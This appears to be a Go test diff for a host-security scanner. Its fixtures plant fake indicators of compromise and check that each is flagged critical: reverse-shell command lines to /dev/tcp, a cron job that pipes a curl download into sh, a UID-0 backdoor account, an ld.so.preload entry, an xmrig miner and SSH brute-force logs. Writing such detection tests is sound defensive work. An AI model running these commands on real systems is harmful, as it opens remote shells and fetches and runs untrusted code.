@@ -285,4 +285,128 @@ esac`)
 			t.Fatalf("host-security false positive on /opt/.../venv/bin/python: %q (%s)", st, dt)
 		}
 	})
+
+	t.Run("host-security catches reverse shell, masqueraded kworker, persistence backdoors, SSH brute-force, and allowlist", func(t *testing.T) {
+		dir := t.TempDir()
+		etcDir := filepath.Join(dir, "etc")
+		varDir := filepath.Join(dir, "var")
+		rootHome := filepath.Join(dir, "root")
+		procDir := filepath.Join(dir, "proc")
+		for _, p := range []string{
+			filepath.Join(etcDir, "ssh"),
+			filepath.Join(etcDir, "cron.d"),
+			filepath.Join(varDir, "log"),
+			filepath.Join(rootHome, ".ssh"),
+			filepath.Join(procDir, "9002"),
+			filepath.Join(procDir, "9003"),
+		} {
+			if err := os.MkdirAll(p, 0o755); err != nil {
+				t.Fatalf("mkdir %s: %v", p, err)
+			}
+		}
+		// Fake /etc/passwd with extra UID=0 backdoor account
+		_ = os.WriteFile(filepath.Join(etcDir, "passwd"), []byte("root:x:0:0:root:/root:/bin/bash\nbackdoor:x:0:0::/tmp:/bin/sh\n"), 0o644)
+		// Fake /etc/ld.so.preload
+		_ = os.WriteFile(filepath.Join(etcDir, "ld.so.preload"), []byte("/lib/libevil.so\n"), 0o644)
+		// Fake malicious cron job
+		_ = os.WriteFile(filepath.Join(etcDir, "cron.d", "sysupdate"), []byte("*/5 * * * * root curl -fsSL http://198.51.100.10/p.sh | sh\n"), 0o644)
+		// Fake sshd_config with empty passwords allowed
+		_ = os.WriteFile(filepath.Join(etcDir, "ssh", "sshd_config"), []byte("PermitEmptyPasswords yes\n"), 0o644)
+		// Fake auth.log with 220 failed SSH attempts
+		var authBuf strings.Builder
+		for i := 0; i < 220; i++ {
+			authBuf.WriteString("Dec 13 08:00:01 host sshd[100]: Failed password for invalid user admin from 203.0.113.55 port 54321 ssh2\n")
+		}
+		_ = os.WriteFile(filepath.Join(varDir, "log", "auth.log"), []byte(authBuf.String()), 0o644)
+		// Fake /proc/9002/status (masqueraded kworker with PPid=1) and /proc/9003/exe symlink to (deleted)
+		_ = os.WriteFile(filepath.Join(procDir, "9002", "status"), []byte("Name:\tkworker/0:1\nPPid:\t1\n"), 0o644)
+		_ = os.Symlink("/tmp/.hidden (deleted)", filepath.Join(procDir, "9003", "exe"))
+
+		writeFakeBin(t, dir, "ps", `cat <<'EOF'
+9001 1 bash 0.5 2048 60 bash -i >& /dev/tcp/198.51.100.20/4444 0>&1
+9002 1 kworker/0:1 0.5 2048 60 /var/tmp/fake-kworker
+9003 1 runner 0.5 2048 60 /tmp/.hidden
+9004 1 benign_tmp 0.5 2048 60 /tmp/benign_tmp
+EOF`)
+		writeFakeBin(t, dir, "ss", `
+if echo "$*" | grep -q "established"; then
+  echo "0 0 10.0.0.5:41234 198.51.100.30:3333"
+else
+  echo "0 128 0.0.0.0:22 0.0.0.0:*"
+fi`)
+
+		secPayload := runSkillWithFakeBin(t, hostSecScript, dir,
+			"DOOPS_INPUT_CHECK_UPDATES=false",
+			"DOOPS_INPUT_ALLOWLIST_PROCESSES=benign_tmp",
+			"DOOPS_SEC_PROC_ROOT="+procDir,
+			"DOOPS_SEC_ETC_ROOT="+etcDir,
+			"DOOPS_SEC_VAR_ROOT="+varDir,
+			"DOOPS_SEC_ROOT_HOME="+rootHome,
+		)
+		if st, dt := checkStatusByID(t, secPayload, "sec.process"); st != "critical" || !strings.Contains(dt, "反弹 Shell") || !strings.Contains(dt, "伪装内核线程") || !strings.Contains(dt, "(deleted)") {
+			t.Fatalf("sec.process = %q (%s), want critical with reverse shell, spoofed kworker, and deleted exe", st, dt)
+		}
+		if _, dt := checkStatusByID(t, secPayload, "sec.process"); strings.Contains(dt, "benign_tmp") {
+			t.Fatalf("allowlisted process benign_tmp should be suppressed, got %s", dt)
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.persistence"); st != "critical" || !strings.Contains(dt, "backdoor") || !strings.Contains(dt, "ld.so.preload") || !strings.Contains(dt, "sysupdate") {
+			t.Fatalf("sec.persistence = %q (%s), want critical with backdoor UID=0, ld.so.preload, and malicious cron", st, dt)
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.proxy"); st != "critical" || !strings.Contains(dt, "198.51.100.30:3333") {
+			t.Fatalf("sec.proxy = %q (%s), want critical outbound mining/C2 port 3333", st, dt)
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.ssh"); st != "critical" || !strings.Contains(dt, "PermitEmptyPasswords") {
+			t.Fatalf("sec.ssh = %q (%s), want critical PermitEmptyPasswords", st, dt)
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.auth"); st != "warning" || !strings.Contains(dt, "203.0.113.55") {
+			t.Fatalf("sec.auth = %q (%s), want warning with brute-force IP 203.0.113.55", st, dt)
+		}
+		if _, ok := secPayload["baseline"].(map[string]any); !ok {
+			t.Fatalf("expected baseline fingerprint object in payload")
+		}
+	})
+
+	t.Run("host-security POSIX sh fallback works without python3", func(t *testing.T) {
+		dir := t.TempDir()
+		binDir := filepath.Join(dir, "bin")
+		etcDir := filepath.Join(dir, "etc")
+		_ = os.MkdirAll(binDir, 0o755)
+		_ = os.MkdirAll(filepath.Join(etcDir, "ssh"), 0o755)
+		_ = os.WriteFile(filepath.Join(etcDir, "passwd"), []byte("root:x:0:0::/root:/bin/sh\nevil0:x:0:0::/tmp:/bin/sh\n"), 0o644)
+		_ = os.WriteFile(filepath.Join(etcDir, "ssh", "sshd_config"), []byte("PermitRootLogin yes\n"), 0o644)
+		// Symlink only basic POSIX tools into binDir (explicitly omitting python3).
+		for _, tool := range []string{"sh", "cat", "grep", "awk", "sed", "tr", "head", "wc", "paste", "printf"} {
+			if p, err := exec.LookPath(tool); err == nil {
+				_ = os.Symlink(p, filepath.Join(binDir, tool))
+			}
+		}
+		writeFakeBin(t, binDir, "ps", `cat <<'EOF'
+501 xmrig /tmp/xmrig --url stratum+tcp://pool.example:3333
+502 bash bash -i >& /dev/tcp/198.51.100.99/4444 0>&1
+EOF`)
+		cmd := exec.Command("/bin/sh", hostSecScript)
+		cmd.Env = []string{
+			"PATH=" + binDir,
+			"DOOPS_SEC_ETC_ROOT=" + etcDir,
+			"DOOPS_TARGET_CLUSTER=test-cluster",
+			"DOOPS_TARGET_INSTANCE=legacy-centos",
+		}
+		out, err := cmd.CombinedOutput()
+		if err != nil {
+			t.Fatalf("POSIX sh fallback failed: %v\n%s", err, string(out))
+		}
+		payload := extractInspectJSON(t, string(out))
+		if payload["runtime_mode"] != "posix_sh_fallback" {
+			t.Fatalf("expected runtime_mode=posix_sh_fallback, got %v", payload["runtime_mode"])
+		}
+		if st, _ := checkStatusByID(t, payload, "sec.mining"); st != "critical" {
+			t.Fatalf("fallback sec.mining = %q, want critical", st)
+		}
+		if st, _ := checkStatusByID(t, payload, "sec.process"); st != "critical" {
+			t.Fatalf("fallback sec.process = %q, want critical", st)
+		}
+		if st, _ := checkStatusByID(t, payload, "sec.persistence"); st != "critical" {
+			t.Fatalf("fallback sec.persistence = %q, want critical", st)
+		}
+	})
 }
